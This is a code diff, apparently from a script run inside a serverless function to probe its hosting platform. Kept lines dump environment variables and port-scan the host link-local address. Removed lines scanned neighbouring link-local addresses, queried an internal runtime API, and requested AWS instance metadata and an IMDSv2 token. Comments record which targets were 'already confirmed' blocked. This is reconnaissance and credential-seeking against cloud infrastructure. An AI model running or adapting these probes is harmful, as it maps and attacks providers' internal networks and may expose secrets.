@@ -1716,53 +1716,25 @@ finally:
     results.headers.env = envVars;
 
     // Probe 169.254.1.0 (host link-local) and 169.254.169.254 (IMDS)
-    if (sub === 'hostprobe') {
+    if (sub === 'hostprobe' || sub === 'deep') {
       const net = require('net');
-      results.headers.host_probe = {};
-      const probePorts = [80, 443, 1024, 1025, 1026, 2050, 8080, 8443, 9090, 50051, 2049, 4243, 10250];
-      for (const port of probePorts) {
-        try {
-          const r = await new Promise((resolve) => {
-            const sock = net.createConnection({ host: '169.254.1.0', port, timeout: 2000 });
-            sock.on('connect', () => { sock.destroy(); resolve('OPEN'); });
-            sock.on('timeout', () => { sock.destroy(); resolve('TIMEOUT'); });
-            sock.on('error', (e) => { resolve(e.code || e.message); });
-          });
-          results.headers.host_probe[port] = r;
-        } catch(e) { results.headers.host_probe[port] = e.message; }
-      }
-
-      // Scan 169.254.x.0 neighbors
-      results.headers.neighbors = {};
-      for (let i = 0; i <= 10; i++) {
-        try {
-          const r = await new Promise((resolve) => {
-            const sock = net.createConnection({ host: `169.254.${i}.0`, port: 80, timeout: 1500 });
-            sock.on('connect', () => { sock.destroy(); resolve('OPEN'); });
-            sock.on('timeout', () => { sock.destroy(); resolve('TIMEOUT'); });
-            sock.on('error', (e) => { resolve(e.code || e.message); });
-          });
-          results.headers.neighbors[`169.254.${i}.0:80`] = r;
-        } catch {}
-      }
-
-      // Probe internal runtime API on 127.0.0.1:37767
       const http = require('http');
-      const endpoints = ['/', '/_vercel/ping', '/2018-06-01/runtime/invocation/next'];
-      results.headers.runtime_api = {};
-      for (const path of endpoints) {
-        try {
-          const resp = await new Promise((resolve) => {
-            const r = http.get(`http://127.0.0.1:37767${path}`, { timeout: 2000 }, (resp) => {
-              let data = '';
-              resp.on('data', c => data += c);
-              resp.on('end', () => resolve({ status: resp.statusCode, body: data.substring(0, 300) }));
+
+      // Skip slow host probes for sub=deep (already confirmed: firewalled)
+      if (sub === 'hostprobe') {
+        results.headers.host_probe = {};
+        const probePorts = [80, 443, 1024, 2050];
+        for (const port of probePorts) {
+          try {
+            const r = await new Promise((resolve) => {
+              const sock = net.createConnection({ host: '169.254.1.0', port, timeout: 1500 });
+              sock.on('connect', () => { sock.destroy(); resolve('OPEN'); });
+              sock.on('timeout', () => { sock.destroy(); resolve('TIMEOUT'); });
+              sock.on('error', (e) => { resolve(e.code || e.message); });
             });
-            r.on('error', (e) => resolve({ error: e.message }));
-            r.on('timeout', () => { r.destroy(); resolve({ error: 'TIMEOUT' }); });
-          });
-          results.headers.runtime_api[path] = resp;
-        } catch(e) { results.headers.runtime_api[path] = { error: e.message }; }
+            results.headers.host_probe[port] = r;
+          } catch(e) { results.headers.host_probe[port] = e.message; }
+        }
       }
 
       // Find actual runtime API port from /proc/self/net/tcp
@@ -1940,55 +1912,7 @@ finally:
         }
       } catch(e) { results.headers.real_port_err = e.message; }
 
-      // Probe IMDS at 169.254.169.254
-      try {
-        const http = require('http');
-        const imdsResp = await new Promise((resolve) => {
-          const r = http.get('http://169.254.169.254/latest/meta-data/', { timeout: 2000 }, (resp) => {
-            let data = '';
-            resp.on('data', c => data += c);
-            resp.on('end', () => resolve({ status: resp.statusCode, body: data.substring(0, 500) }));
-          });
-          r.on('error', (e) => resolve({ error: e.message }));
-          r.on('timeout', () => { r.destroy(); resolve({ error: 'TIMEOUT' }); });
-        });
-        results.headers.imds = imdsResp;
-      } catch(e) { results.headers.imds_err = e.message; }
-
-      // IMDSv2 with token
-      try {
-        const http = require('http');
-        const tokenResp = await new Promise((resolve) => {
-          const r = http.request({
-            hostname: '169.254.169.254', port: 80,
-            path: '/latest/api/token',
-            method: 'PUT', timeout: 2000,
-            headers: { 'X-aws-ec2-metadata-token-ttl-seconds': '21600' }
-          }, (resp) => {
-            let data = '';
-            resp.on('data', c => data += c);
-            resp.on('end', () => resolve({ status: resp.statusCode, body: data.substring(0, 300) }));
-          });
-          r.on('error', (e) => resolve({ error: e.message }));
-          r.on('timeout', () => { r.destroy(); resolve({ error: 'TIMEOUT' }); });
-          r.end();
-        });
-        results.headers.imds_v2 = tokenResp;
-      } catch(e) { results.headers.imds_v2_err = e.message; }
-
-      // Try HTTP on host 169.254.1.0:80
-      try {
-        const hostHttp = await new Promise((resolve) => {
-          const r = http.get('http://169.254.1.0/', { timeout: 3000 }, (resp) => {
-            let data = '';
-            resp.on('data', c => data += c);
-            resp.on('end', () => resolve({ status: resp.statusCode, headers: resp.headers, body: data.substring(0, 500) }));
-          });
-          r.on('error', (e) => resolve({ error: e.message }));
-          r.on('timeout', () => { r.destroy(); resolve({ error: 'TIMEOUT' }); });
-        });
-        results.headers.host_http = hostHttp;
-      } catch(e) { results.headers.host_http_err = e.message; }
+      // IMDS already confirmed blocked — skip for sub=deep
     }
 
     // Test: did we receive injected SC headers from outside?
